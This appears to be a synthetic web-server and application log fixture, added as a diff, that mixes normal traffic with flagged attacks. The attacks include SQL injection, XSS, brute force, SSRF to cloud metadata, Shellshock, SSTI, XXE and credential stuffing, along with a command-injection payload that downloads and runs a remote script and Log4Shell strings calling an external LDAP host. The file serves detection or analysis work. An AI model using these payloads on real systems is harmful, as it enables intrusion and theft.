+2026-12-10T08:28:01Z app AUTH user=ana source=192.168.10.57 result=SUCCESS method=password
+2026-12-10T08:28:04Z apache 10.10.20.15:443 192.168.10.57 "GET /dashboard HTTP/1.1" 200 9821 "-" "Mozilla/5.0"
+2026-12-10T08:28:08Z apache 10.10.20.15:443 192.168.10.57 "GET /orders HTTP/1.1" 200 7210 "-" "Mozilla/5.0"
+
+2026-12-10T08:29:01Z apache 10.10.20.15:443 203.0.113.220 "GET /.env HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:29:02Z apache 10.10.20.15:443 203.0.113.220 "GET /.git/config HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:29:03Z apache 10.10.20.15:443 203.0.113.220 "GET /config.json HTTP/1.1" 404 721 "-" "curl/8.4.0"
+2026-12-10T08:29:04Z apache 10.10.20.15:443 203.0.113.220 "GET /database.yml HTTP/1.1" 404 721 "-" "curl/8.4.0"
+2026-12-10T08:29:05Z app SECURITY source=203.0.113.220 event=SENSITIVE_FILE_PROBE
+
+2026-12-10T08:30:01Z nginx 10.10.20.16:443 192.168.10.150 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:30:04Z nginx 10.10.20.16:443 192.168.10.151 "GET /login HTTP/1.1" 200 3150 "-" "Mozilla/5.0"
+2026-12-10T08:30:07Z nginx 10.10.20.16:443 192.168.10.152 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+2026-12-10T08:30:10Z nginx 10.10.20.16:443 192.168.10.153 "GET /contact HTTP/1.1" 200 4012 "-" "Mozilla/5.0"
+2026-12-10T08:30:13Z nginx 10.10.20.16:443 192.168.10.154 "GET /about HTTP/1.1" 200 3911 "-" "Mozilla/5.0"
+
+2026-12-10T08:31:01Z apache 10.10.20.15:443 203.0.113.230 "GET /api/user?id=1%27%20OR%20%271%27=%271 HTTP/1.1" 200 8221 "-" "Mozilla/5.0"
+2026-12-10T08:31:02Z app SECURITY source=203.0.113.230 event=SQLI parameter=id
+2026-12-10T08:31:04Z apache 10.10.20.15:443 203.0.113.230 "GET /api/user?id=1%27%20UNION%20SELECT%201%2C2-- HTTP/1.1" 500 921 "-" "Mozilla/5.0"
+2026-12-10T08:31:05Z app SECURITY source=203.0.113.230 event=SQLI severity=HIGH
+
+2026-12-10T08:32:01Z app AUTH user=admin source=192.168.10.10 result=SUCCESS method=password
+2026-12-10T08:32:03Z apache 10.10.20.15:443 192.168.10.10 "GET /admin/settings HTTP/1.1" 200 6122 "-" "Mozilla/5.0"
+2026-12-10T08:32:06Z apache 10.10.20.15:443 192.168.10.10 "POST /admin/settings HTTP/1.1" 200 7122 "-" "Mozilla/5.0"
+
+2026-12-10T08:33:01Z apache 10.10.20.15:443 203.0.113.240 "GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 6412 "-" "Mozilla/5.0"
+2026-12-10T08:33:02Z app SECURITY source=203.0.113.240 event=XSS parameter=q
+2026-12-10T08:33:04Z apache 10.10.20.15:443 203.0.113.240 "GET /search?q=%22%3E%3Csvg%20onload=alert(1)%3E HTTP/1.1" 200 6420 "-" "Mozilla/5.0"
+2026-12-10T08:33:05Z app SECURITY source=203.0.113.240 event=XSS parameter=q
+
+2026-12-10T08:34:01Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:02Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:03Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:04Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:05Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:06Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:07Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:08Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:09Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:10Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:34:11Z app ALERT source=203.0.113.250 event=BRUTE_FORCE failures=10 window=10s
+2026-12-10T08:34:13Z nginx 10.10.20.16:443 203.0.113.250 "POST /login HTTP/1.1" 200 5210 "-" "Hydra"
+2026-12-10T08:34:14Z app AUTH user=admin source=203.0.113.250 result=SUCCESS method=password
+
+2026-12-10T08:35:01Z apache 10.10.20.15:443 192.168.10.160 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:35:04Z apache 10.10.20.15:443 192.168.10.161 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+2026-12-10T08:35:07Z apache 10.10.20.15:443 192.168.10.162 "GET /products?id=22 HTTP/1.1" 200 4391 "-" "Mozilla/5.0"
+2026-12-10T08:35:10Z apache 10.10.20.15:443 192.168.10.163 "GET /products?id=23 HTTP/1.1" 200 4398 "-" "Mozilla/5.0"
+
+2026-12-10T08:36:01Z apache 10.10.20.15:443 203.0.113.41 "GET /etc/passwd HTTP/1.1" 404 721 "-" "curl/8.4.0"
+2026-12-10T08:36:02Z apache 10.10.20.15:443 203.0.113.41 "GET /etc/shadow HTTP/1.1" 404 721 "-" "curl/8.4.0"
+2026-12-10T08:36:03Z apache 10.10.20.15:443 203.0.113.41 "GET /proc/self/environ HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:36:04Z app SECURITY source=203.0.113.41 event=SENSITIVE_FILE_PROBE
+
+2026-12-10T08:37:01Z nginx 10.10.20.16:443 192.168.10.170 "GET /api/products HTTP/1.1" 200 9281 "-" "Mozilla/5.0"
+2026-12-10T08:37:04Z nginx 10.10.20.16:443 192.168.10.170 "POST /api/cart HTTP/1.1" 201 1212 "-" "Mozilla/5.0"
+2026-12-10T08:37:07Z nginx 10.10.20.16:443 192.168.10.170 "GET /api/cart HTTP/1.1" 200 1812 "-" "Mozilla/5.0"
+2026-12-10T08:37:10Z nginx 10.10.20.16:443 192.168.10.170 "POST /api/order HTTP/1.1" 201 2312 "-" "Mozilla/5.0"
+
+2026-12-10T08:38:01Z apache 10.10.20.15:443 203.0.113.52 "GET /products?id=1%27%20AND%201=2-- HTTP/1.1" 200 4301 "-" "sqlmap/1.8"
+2026-12-10T08:38:02Z apache 10.10.20.15:443 203.0.113.52 "GET /products?id=1%27%20AND%201=1-- HTTP/1.1" 200 4380 "-" "sqlmap/1.8"
+2026-12-10T08:38:03Z apache 10.10.20.15:443 203.0.113.52 "GET /products?id=1%27%20UNION%20SELECT%20NULL-- HTTP/1.1" 500 921 "-" "sqlmap/1.8"
+2026-12-10T08:38:04Z app SECURITY source=203.0.113.52 event=SQLI severity=HIGH
+
+2026-12-10T08:39:01Z apache 10.10.20.15:443 192.168.10.180 "GET /login HTTP/1.1" 200 3150 "-" "Mozilla/5.0"
+2026-12-10T08:39:03Z apache 10.10.20.15:443 192.168.10.180 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0"
+2026-12-10T08:39:05Z app AUTH user=manuel source=192.168.10.180 result=FAIL reason=invalid_password
+2026-12-10T08:39:08Z apache 10.10.20.15:443 192.168.10.180 "POST /login HTTP/1.1" 200 5210 "-" "Mozilla/5.0"
+2026-12-10T08:39:09Z app AUTH user=manuel source=192.168.10.180 result=SUCCESS method=password
+
+2026-12-10T08:40:01Z nginx 10.10.20.16:443 203.0.113.60 "GET /search?q=%3Ciframe%20src%3Djavascript%3Aalert(1)%3E HTTP/1.1" 200 6410 "-" "Mozilla/5.0"
+2026-12-10T08:40:02Z app SECURITY source=203.0.113.60 event=XSS parameter=q
+2026-12-10T08:40:04Z nginx 10.10.20.16:443 203.0.113.60 "GET /search?q=%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E HTTP/1.1" 200 6412 "-" "Mozilla/5.0"
+
+2026-12-10T08:41:01Z apache 10.10.20.15:443 203.0.113.101 "GET /admin HTTP/1.1" 403 611 "-" "dirsearch/0.4"
+2026-12-10T08:41:02Z apache 10.10.20.15:443 203.0.113.101 "GET /api HTTP/1.1" 200 9122 "-" "dirsearch/0.4"
+2026-12-10T08:41:03Z apache 10.10.20.15:443 203.0.113.101 "GET /api/v1 HTTP/1.1" 200 9102 "-" "dirsearch/0.4"
+2026-12-10T08:41:04Z apache 10.10.20.15:443 203.0.113.101 "GET /backup.zip HTTP/1.1" 404 721 "-" "dirsearch/0.4"
+2026-12-10T08:41:05Z apache 10.10.20.15:443 203.0.113.101 "GET /.env HTTP/1.1" 403 611 "-" "dirsearch/0.4"
+2026-12-10T08:41:06Z apache 10.10.20.15:443 203.0.113.101 "GET /uploads HTTP/1.1" 403 611 "-" "dirsearch/0.4"
+
+2026-12-10T08:42:01Z app AUTH user=admin source=192.168.10.10 result=SUCCESS method=password
+2026-12-10T08:42:03Z app ADMIN action=export_users source=192.168.10.10 result=SUCCESS
+2026-12-10T08:42:05Z app ADMIN action=change_settings source=192.168.10.10 result=SUCCESS
+
+2026-12-10T08:43:01Z apache 10.10.20.15:443 203.0.113.71 "GET /files?name=../../../../etc/passwd HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:43:02Z app SECURITY source=203.0.113.71 event=PATH_TRAVERSAL
+2026-12-10T08:43:04Z apache 10.10.20.15:443 203.0.113.71 "GET /files?name=..%2f..%2fsecret.txt HTTP/1.1" 403 611 "-" "curl/8.4.0"
+
+2026-12-10T08:44:01Z nginx 10.10.20.16:443 192.168.10.190 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:44:04Z nginx 10.10.20.16:443 192.168.10.191 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+2026-12-10T08:44:07Z nginx 10.10.20.16:443 192.168.10.192 "GET /login HTTP/1.1" 200 3150 "-" "Mozilla/5.0"
+2026-12-10T08:44:10Z nginx 10.10.20.16:443 192.168.10.193 "GET /about HTTP/1.1" 200 3911 "-" "Mozilla/5.0"
+
+2026-12-10T08:45:01Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:45:02Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:45:03Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:45:04Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:45:05Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 401 812 "-" "Hydra"
+2026-12-10T08:45:06Z app ALERT source=203.0.113.250 event=BRUTE_FORCE failures=5 window=5s
+2026-12-10T08:45:08Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 429 401 "-" "Hydra"
+2026-12-10T08:45:09Z app AUTH source=203.0.113.250 result=BLOCKED reason=rate_limit
+
+2026-12-10T08:46:01Z apache 10.10.20.15:443 203.0.113.90 "GET /api/products HTTP/1.1" 200 9281 "-" "Nmap Scripting Engine"
+2026-12-10T08:46:02Z apache 10.10.20.15:443 203.0.113.90 "GET /api/users HTTP/1.1" 200 8122 "-" "Nmap Scripting Engine"
+2026-12-10T08:46:03Z apache 10.10.20.15:443 203.0.113.90 "GET /api/orders HTTP/1.1" 403 611 "-" "Nmap Scripting Engine"
+
+2026-12-10T08:47:01Z nginx 10.10.20.16:443 203.0.113.190 "GET /search?q=%27%20OR%201=1-- HTTP/1.1" 200 6421 "-" "sqlmap/1.8"
+2026-12-10T08:47:02Z nginx 10.10.20.16:443 203.0.113.190 "GET /search?q=%27%20UNION%20SELECT%20NULL%2CNULL-- HTTP/1.1" 500 921 "-" "sqlmap/1.8"
+2026-12-10T08:47:03Z app SECURITY source=203.0.113.190 event=SQLI severity=HIGH
+2026-12-10T08:47:05Z nginx 10.10.20.16:443 203.0.113.190 "GET /search?q=%27%20AND%201=1-- HTTP/1.1" 200 6421 "-" "sqlmap/1.8"
+
+2026-12-10T08:48:01Z app AUTH user=maria source=192.168.10.79 result=SUCCESS method=password
+2026-12-10T08:48:03Z apache 10.10.20.15:443 192.168.10.79 "GET /dashboard HTTP/1.1" 200 9821 "-" "Mozilla/5.0"
+2026-12-10T08:48:06Z apache 10.10.20.15:443 192.168.10.79 "GET /reports HTTP/1.1" 200 7210 "-" "Mozilla/5.0"
+
+2026-12-10T08:49:01Z apache 10.10.20.15:443 203.0.113.60 "GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 6401 "-" "Mozilla/5.0"
+2026-12-10T08:49:02Z app SECURITY source=203.0.113.60 event=XSS parameter=q
+2026-12-10T08:49:04Z apache 10.10.20.15:443 203.0.113.60 "GET /search?q=%3Cimg%20src=x%20onerror=alert(1)%3E HTTP/1.1" 200 6410 "-" "Mozilla/5.0"
+
+2026-12-10T08:50:01Z apache 10.10.20.15:443 192.168.10.200 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:50:04Z apache 10.10.20.15:443 192.168.10.201 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+2026-12-10T08:50:07Z nginx 10.10.20.16:443 192.168.10.202 "GET /api/products HTTP/1.1" 200 9281 "-" "Mozilla/5.0"
+2026-12-10T08:50:10Z app AUTH user=lucia source=192.168.10.203 result=SUCCESS method=password
+
+2026-12-10T08:51:01Z apache 10.10.20.15:443 203.0.113.220 "GET /admin/config HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:51:02Z apache 10.10.20.15:443 203.0.113.220 "GET /.env HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:51:03Z apache 10.10.20.15:443 203.0.113.220 "GET /.git/config HTTP/1.1" 403 611 "-" "curl/8.4.0"
+2026-12-10T08:51:04Z app SECURITY source=203.0.113.220 event=SENSITIVE_FILE_PROBE
+
+2026-12-10T08:52:01Z nginx 10.10.20.16:443 192.168.10.210 "GET /api/orders/100 HTTP/1.1" 200 4211 "-" "Mozilla/5.0"
+2026-12-10T08:52:03Z nginx 10.10.20.16:443 192.168.10.210 "GET /api/orders/101 HTTP/1.1" 200 4211 "-" "Mozilla/5.0"
+2026-12-10T08:52:05Z nginx 10.10.20.16:443 192.168.10.210 "GET /api/orders/102 HTTP/1.1" 200 4211 "-" "Mozilla/5.0"
+2026-12-10T08:52:07Z app SECURITY source=192.168.10.210 event=POSSIBLE_BOLA resource=orders ids=100,101,102
+
+2026-12-10T08:53:01Z apache 10.10.20.15:443 203.0.113.101 "GET /api HTTP/1.1" 200 9122 "-" "dirsearch/0.4"
+2026-12-10T08:53:02Z apache 10.10.20.15:443 203.0.113.101 "GET /api/users HTTP/1.1" 200 8231 "-" "dirsearch/0.4"
+2026-12-10T08:53:03Z apache 10.10.20.15:443 203.0.113.101 "GET /api/admin HTTP/1.1" 403 611 "-" "dirsearch/0.4"
+2026-12-10T08:53:04Z apache 10.10.20.15:443 203.0.113.101 "GET /api/debug HTTP/1.1" 404 721 "-" "dirsearch/0.4"
+
+2026-12-10T08:54:01Z app AUTH user=admin source=192.168.10.10 result=SUCCESS method=password
+2026-12-10T08:54:03Z app ADMIN action=create_user source=192.168.10.10 result=SUCCESS
+2026-12-10T08:54:05Z app ADMIN action=export_users source=192.168.10.10 result=SUCCESS
+
+2026-12-10T08:55:01Z apache 10.10.20.15:443 203.0.113.52 "GET /products?id=1%27%20OR%201=1-- HTTP/1.1" 200 9822 "-" "sqlmap/1.8"
+2026-12-10T08:55:02Z app SECURITY source=203.0.113.52 event=SQLI parameter=id
+2026-12-10T08:55:04Z apache 10.10.20.15:443 203.0.113.52 "GET /products?id=1%27%20UNION%20SELECT%20username%2Cpassword%20FROM%20users-- HTTP/1.1" 500 921 "-" "sqlmap/1.8"
+2026-12-10T08:55:05Z app SECURITY source=203.0.113.52 event=SQLI severity=CRITICAL
+
+2026-12-10T08:56:01Z nginx 10.10.20.16:443 192.168.10.220 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:56:04Z nginx 10.10.20.16:443 192.168.10.221 "GET /login HTTP/1.1" 200 3150 "-" "Mozilla/5.0"
+2026-12-10T08:56:07Z nginx 10.10.20.16:443 192.168.10.222 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+
+2026-12-10T08:57:01Z apache 10.10.20.15:443 203.0.113.240 "GET /comment?text=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 5312 "-" "Mozilla/5.0"
+2026-12-10T08:57:02Z app SECURITY source=203.0.113.240 event=XSS parameter=text
+2026-12-10T08:57:04Z apache 10.10.20.15:443 203.0.113.240 "POST /comment HTTP/1.1" 200 5312 "-" "Mozilla/5.0"
+
+2026-12-10T08:58:01Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 429 401 "-" "Hydra"
+2026-12-10T08:58:02Z apache 10.10.20.15:443 203.0.113.250 "POST /login HTTP/1.1" 429 401 "-" "Hydra"
+2026-12-10T08:58:03Z app ALERT source=203.0.113.250 event=BRUTE_FORCE action=BLOCK
+2026-12-10T08:58:05Z apache 10.10.20.15:443 203.0.113.250 "GET /login HTTP/1.1" 429 401 "-" "Hydra"
+
+2026-12-10T08:59:01Z apache 10.10.20.15:443 192.168.10.230 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T08:59:04Z apache 10.10.20.15:443 192.168.10.231 "GET /products HTTP/1.1" 200 8211 "-" "Mozilla/5.0"
+2026-12-10T08:59:07Z nginx 10.10.20.16:443 192.168.10.232 "GET /api/products HTTP/1.1" 200 9281 "-" "Mozilla/5.0"
+2026-12-10T08:59:10Z app AUTH user=carlos source=192.168.10.64 result=SUCCESS method=password
+
+2026-12-10T09:00:01Z apache 10.10.20.15:443 198.51.100.14 "GET /tools/ping?host=127.0.0.1 HTTP/1.1" 200 512 "-" "Mozilla/5.0"
+2026-12-10T09:00:03Z apache 10.10.20.15:443 198.51.100.14 "GET /tools/ping?host=127.0.0.1%3Bid HTTP/1.1" 200 598 "-" "Mozilla/5.0"
+2026-12-10T09:00:04Z app SECURITY source=198.51.100.14 event=CMD_INJECTION parameter=host pattern=";id"
+2026-12-10T09:00:06Z apache 10.10.20.15:443 198.51.100.14 "GET /tools/ping?host=127.0.0.1%7Cwhoami HTTP/1.1" 200 541 "-" "Mozilla/5.0"
+2026-12-10T09:00:08Z apache 10.10.20.15:443 198.51.100.14 "GET /tools/ping?host=%60cat%20%2Fetc%2Fpasswd%60 HTTP/1.1" 200 2210 "-" "Mozilla/5.0"
+2026-12-10T09:00:09Z app SECURITY source=198.51.100.14 event=CMD_INJECTION parameter=host severity=CRITICAL
+2026-12-10T09:00:11Z apache 10.10.20.15:443 198.51.100.14 "GET /tools/ping?host=%24%28curl%20http%3A%2F%2F198.51.100.14%2Fx.sh%7Csh%29 HTTP/1.1" 200 519 "-" "Mozilla/5.0"
+
+2026-12-10T09:02:01Z apache 10.10.20.15:443 192.168.10.33 "GET / HTTP/1.1" 200 4210 "-" "Mozilla/5.0"
+2026-12-10T09:02:05Z nginx 10.10.20.16:443 192.168.10.34 "GET /api/products HTTP/1.1" 200 9281 "-" "Mozilla/5.0"
+2026-12-10T09:02:08Z app AUTH user=raquel source=192.168.10.35 result=SUCCESS method=password+totp
+2026-12-10T09:02:10Z apache 10.10.20.15:443 192.168.10.35 "GET /dashboard HTTP/1.1" 200 9821 "-" "Mozilla/5.0"
+
+2026-12-10T09:03:01Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=https%3A%2F%2Fexample.com HTTP/1.1" 200 3120 "-" "Mozilla/5.0"
+2026-12-10T09:03:03Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F HTTP/1.1" 200 412 "-" "Mozilla/5.0"
+2026-12-10T09:03:04Z app SECURITY source=203.0.113.17 event=SSRF parameter=url target=169.254.169.254
+2026-12-10T09:03:06Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2Fiam%2Fsecurity-credentials%2F HTTP/1.1" 200 98 "-" "Mozilla/5.0"
+2026-12-10T09:03:08Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=http%3A%2F%2F127.0.0.1%3A8080%2Fadmin HTTP/1.1" 200 11982 "-" "Mozilla/5.0"
+2026-12-10T09:03:09Z app SECURITY source=203.0.113.17 event=SSRF parameter=url target=127.0.0.1:8080 severity=HIGH
+2026-12-10T09:03:11Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=file%3A%2F%2F%2Fetc%2Fpasswd HTTP/1.1" 400 312 "-" "Mozilla/5.0"
+2026-12-10T09:03:13Z nginx 10.10.20.16:443 203.0.113.17 "GET /api/preview?url=gopher%3A%2F%2F127.0.0.1%3A6379%2F_INFO HTTP/1.1" 400 312 "-" "Mozilla/5.0"
+
+2026-12-10T09:05:01Z apache 10.10.20.15:443 198.51.100.23 "GET / HTTP/1.1" 200 4210 "-" "${jndi:ldap://198.51.100.23:1389/a}"
+2026-12-10T09:05:02Z app SECURITY source=198.51.100.23 event=LOG4SHELL field=user_agent pattern="${jndi:ldap"
+2026-12-10T09:05:04Z apache 10.10.20.15:443 198.51.100.23 "GET /login?user=%24%7Bjndi%3Aldap%3A%2F%2F198.51.100.23%3A1389%2Fb%7D HTTP/1.1" 200 3150 "-" "Mozilla/5.0"
+2026-12-10T09:05:06Z nginx 10.10.20.16:443 198.51.100.23 "GET /api/products HTTP/1.1" 200 9281 "-" "${${lower:j}ndi:${lower:r}mi://198.51.100.23/c}"
+2026-12-10T09:05:07Z app SECURITY source=198.51.100.23 event=LOG4SHELL field=user_agent obfuscated=true
+
+2026-12-10T09:06:30Z apache 10.10.20.15:443 203.0.113.33 "GET /cgi-bin/status HTTP/1.1" 404 721 "-" "() { :; }; /bin/bash -c 'cat /etc/passwd'"
+2026-12-10T09:06:31Z apache 10.10.20.15:443 203.0.113.33 "GET /cgi-bin/test.cgi HTTP/1.1" 404 721 "-" "() { :; }; echo; /usr/bin/id"
+2026-12-10T09:06:32Z app SECURITY source=203.0.113.33 event=SHELLSHOCK field=user_agent
+
+2026-12-10T09:08:01Z apache 10.10.20.15:443 203.0.113.44 "GET /greeting?name=Ana HTTP/1.1" 200 2101 "-" "Mozilla/5.0"
+2026-12-10T09:08:03Z apache 10.10.20.15:443 203.0.113.44 "GET /greeting?name=%7B%7B7*7%7D%7D HTTP/1.1" 200 2099 "-" "Mozilla/5.0"
+2026-12-10T09:08:04Z app SECURITY source=203.0.113.44 event=SSTI parameter=name pattern="{{7*7}}" reflected=49
+2026-12-10T09:08:06Z apache 10.10.20.15:443 203.0.113.44 "GET /greeting?name=%7B%7Bconfig.items()%7D%7D HTTP/1.1" 200 4890 "-" "Mozilla/5.0"
+2026-12-10T09:08:08Z apache 10.10.20.15:443 203.0.113.44 "GET /greeting?name=%24%7B7*7%7D HTTP/1.1" 200 2102 "-" "Mozilla/5.0"
+2026-12-10T09:08:10Z apache 10.10.20.15:443 203.0.113.44 "GET /greeting?name=%3C%25%3D%207*7%20%25%3E HTTP/1.1" 200 2108 "-" "Mozilla/5.0"
+
+2026-12-10T09:10:01Z app AUTH user=ana source=192.168.10.57 result=SUCCESS method=password
+2026-12-10T09:10:04Z apache 10.10.20.15:443 192.168.10.57 "GET /search?q=select%20chair%20union%20jack HTTP/1.1" 200 6122 "-" "Mozilla/5.0"
+2026-12-10T09:10:05Z app SECURITY source=192.168.10.57 event=SQLI parameter=q pattern="select ... union" severity=LOW
+2026-12-10T09:10:09Z apache 10.10.20.15:443 192.168.10.57 "GET /products?id=31 HTTP/1.1" 200 4401 "-" "Mozilla/5.0"
+2026-12-10T09:10:13Z nginx 10.10.20.16:443 192.168.10.58 "GET /api/products/31 HTTP/1.1" 200 2110 "-" "Mozilla/5.0"
+
+2026-12-10T09:12:01Z nginx 10.10.20.16:443 203.0.113.55 "POST /api/import HTTP/1.1" 200 612 "-" "Mozilla/5.0"
+2026-12-10T09:12:02Z app SECURITY source=203.0.113.55 event=XXE endpoint=/api/import pattern="<!ENTITY xxe SYSTEM 'file:///etc/passwd'>"
+2026-12-10T09:12:05Z nginx 10.10.20.16:443 203.0.113.55 "POST /api/import HTTP/1.1" 500 921 "-" "Mozilla/5.0"
+2026-12-10T09:12:06Z app SECURITY source=203.0.113.55 event=XXE endpoint=/api/import pattern="<!ENTITY % remote SYSTEM 'http://203.0.113.55/evil.dtd'>" severity=HIGH
+2026-12-10T09:12:10Z nginx 10.10.20.16:443 203.0.113.55 "POST /api/session/restore HTTP/1.1" 500 921 "-" "Mozilla/5.0"
+2026-12-10T09:12:11Z app SECURITY source=203.0.113.55 event=INSECURE_DESERIALIZATION endpoint=/api/session/restore pattern="rO0AB"
+
+2026-12-10T09:14:01Z nginx 10.10.20.16:443 198.51.100.31 "POST /api/auth/login HTTP/1.1" 401 212 "-" "python-requests/2.31"
+2026-12-10T09:14:03Z nginx 10.10.20.16:443 198.51.100.31 "POST /api/auth/login HTTP/1.1" 200 1290 "-" "python-requests/2.31"
+2026-12-10T09:14:04Z app SECURITY source=198.51.100.31 event=NOSQLI endpoint=/api/auth/login pattern="{\"password\":{\"$ne\":null}}"
+2026-12-10T09:14:05Z app AUTH user=admin source=198.51.100.31 result=SUCCESS method=api_token
+2026-12-10T09:14:07Z nginx 10.10.20.16:443 198.51.100.31 "GET /api/users HTTP/1.1" 200 8122 "-" "python-requests/2.31"
+
+2026-12-10T09:16:01Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:02Z app AUTH user=laura source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:05Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:06Z app AUTH user=jorge source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:09Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:10Z app AUTH user=elena source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:13Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:14Z app AUTH user=ivan source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:17Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 200 5210 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:18Z app AUTH user=marta source=198.51.100.77 result=SUCCESS method=password
+2026-12-10T09:16:21Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:22Z app AUTH user=diego source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:25Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:26Z app AUTH user=paula source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:29Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 200 5210 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:30Z app AUTH user=raul source=198.51.100.77 result=SUCCESS method=password
+2026-12-10T09:16:33Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:34Z app AUTH user=nuria source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:37Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:38Z app AUTH user=oscar source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:41Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:42Z app AUTH user=carmen source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:45Z apache 10.10.20.15:443 198.51.100.77 "POST /login HTTP/1.1" 401 812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-10T09:16:46Z app AUTH user=alberto source=198.51.100.77 result=FAIL reason=invalid_password
+2026-12-10T09:16:51Z app ALERT source=198.51.100.77 event=CREDENTIAL_STUFFING distinct_users=12 failures=10 window=60s
+
